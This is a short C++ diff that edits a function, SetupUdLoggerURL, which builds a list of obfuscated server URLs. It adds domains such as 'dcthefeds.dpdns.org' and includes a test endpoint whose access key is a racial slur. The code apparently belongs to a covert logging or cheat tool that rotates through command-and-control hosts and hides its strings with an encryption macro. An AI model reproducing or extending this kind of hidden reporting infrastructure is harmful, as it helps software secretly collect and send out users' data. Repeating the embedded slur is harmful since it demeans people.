@@ -494,13 +494,14 @@ auto UdLoggerURL = std::string( );
 
 void SetupUdLoggerURL( ) {
     std::vector<std::string> urls = {
+        EC( "http://irisyk.ignorelist.com" ),
+        EC( "https://dcthefeds.dpdns.org" ),
         EC( "https://denis.backtrack.lol" ),
         EC( "https://services.vaultify.pro" ),
         EC( "http://services.vatality.online" ),
         EC( "https://services.irisfn.xyz" ),
         EC( "https://services.udman.xyz" ),
-        EC( "https://udlogger.website" ),
-        EC( "http://irisyk.ignorelist.com" )
+        EC( "https://udlogger.website" )
     };
 
     auto testEndpoint = EC( "/basicauth/api/?accesskey=nigger&type=getallmethods" );
